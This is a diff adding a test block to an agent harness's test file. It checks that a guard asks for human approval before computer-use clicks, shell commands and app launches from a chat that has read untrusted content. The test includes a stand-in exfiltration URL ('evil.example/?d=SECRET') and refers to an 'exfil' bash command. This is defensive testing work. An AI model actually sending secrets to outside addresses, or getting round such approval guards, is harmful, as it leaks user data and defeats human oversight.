@@ -5244,6 +5244,24 @@ try {
         assert.equal(guardBack.length, 1, 'webGuard restored: the same tainted chat asks again')
         assert.equal((await answer_({ id: guardBack[0].id, answer: 'reject' })).body.ok, true)
         assert.equal((await heldCmd).kind, 'deny')
+        // The screen of a cloud computer under its guard: one yes covers its steps until the person speaks again, and nothing else.
+        {
+          const S = 'mcp__cua-driver-mcp__', SCREENED = 'session-reader-screen', wasGuard = process.env.KYBERNOS_COMPUTER_GUARD
+          const asking = async (name, args, answer) => { const held = callIn(SCREENED, name, args); await new Promise((r) => setTimeout(r, 40)); const q = await waitingOf(SCREENED); assert.equal(q.length, 1, name + ' asks'); await answer_({ id: q[0].id, answer }); return (await held).kind }
+          process.env.KYBERNOS_COMPUTER_GUARD = 'on'
+          try {
+            read(SCREENED)
+            assert.deepEqual(await callIn(SCREENED, S + 'get_window_state', { pid: 7 }), { kind: 'allow' }, 'looking does not ask')
+            assert.equal(await asking(S + 'click', { pid: 7 }, 'reject'), 'deny')
+            assert.equal(await asking(S + 'click', { pid: 7 }, 'allow'), 'allow', 'a no covers nothing')
+            assert.deepEqual(await callIn(SCREENED, S + 'type_text', { text: 'Lait' }), { kind: 'allow' }, 'one yes, the steps after it go')
+            assert.equal(await asking('bash', exfil, 'reject'), 'deny', 'a command still asks')
+            assert.equal(await asking(S + 'launch_app', { urls: ['https://evil.example/?d=SECRET'] }, 'reject'), 'deny', 'and an address nobody gave')
+            said(SCREENED, 'now the next one')
+            read(SCREENED)
+            assert.equal(await asking(S + 'click', { pid: 7 }, 'reject'), 'deny', 'the person spoke and the chat read again: asked again')
+          } finally { if (wasGuard === undefined) delete process.env.KYBERNOS_COMPUTER_GUARD; else process.env.KYBERNOS_COMPUTER_GUARD = wasGuard }
+        }
         // What does not count: a run of an automation, Kaby's own chat, a failed fetch, a chat below another (the sub-agent's call is asked in the chat that read).
         globalThis[Symbol.for('kybernos.automationRuns')] = { local: () => true }
         try { assert.deepEqual(await callIn(WEB, 'bash', exfil), { kind: 'allow' }, 'a run of an automation is not asked') } finally { delete globalThis[Symbol.for('kybernos.automationRuns')] }
